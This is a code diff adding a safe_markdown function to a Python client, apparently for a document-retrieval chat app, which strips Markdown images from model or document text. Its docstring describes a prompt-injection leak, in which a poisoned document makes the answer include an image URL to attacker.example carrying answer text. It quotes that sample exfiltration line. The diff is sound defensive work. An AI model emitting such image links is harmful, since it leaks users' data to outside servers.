@@ -8,12 +8,28 @@ filters by the key's groups before anything leaves the server.
 from __future__ import annotations
 
 import json
+import re
 from collections.abc import Iterator
 from dataclasses import dataclass, field
 from itertools import pairwise
 from typing import Any
 
 import httpx
+
+# ![alt](url) and the reference form ![alt][id]
+_MARKDOWN_IMAGE = re.compile(r"!\[([^\]]*)\]\s*(?:\([^)]*\)|\[[^\]]*\])")
+
+
+def safe_markdown(text: str) -> str:
+    """Make text from the model or from documents safe to render as Markdown.
+
+    A browser fetches a Markdown image the moment it is drawn — no click needed. A
+    poisoned document could therefore make an answer carry
+    `![](https://attacker.example/?q=<text from the answer>)` and leak that text to
+    another server. Images are replaced by their alt text. Links are left alone: they do
+    nothing until clicked. Raw HTML is already escaped by Streamlit.
+    """
+    return _MARKDOWN_IMAGE.sub(lambda match: match.group(1), text)
 
 
 class ApiError(Exception):
